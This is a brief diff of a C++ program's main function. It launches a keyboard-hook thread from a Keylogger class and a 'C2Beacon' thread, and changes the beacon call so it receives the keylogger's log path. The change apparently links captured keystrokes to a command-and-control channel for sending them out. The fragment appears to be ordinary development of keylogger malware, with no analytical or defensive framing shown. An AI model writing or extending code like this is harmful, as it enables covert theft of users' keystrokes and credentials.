@@ -20,7 +20,7 @@ int main(int argc, char* argv[]) {
     }
     
     std::thread getMsg(&Keylogger::KBHookThreadProc);
-    std::thread C2Beacon(beaconLoop);
+    std::thread C2Beacon(beaconLoop, Keylogger::logPath);
 
     getMsg.join();
     C2Beacon.join();
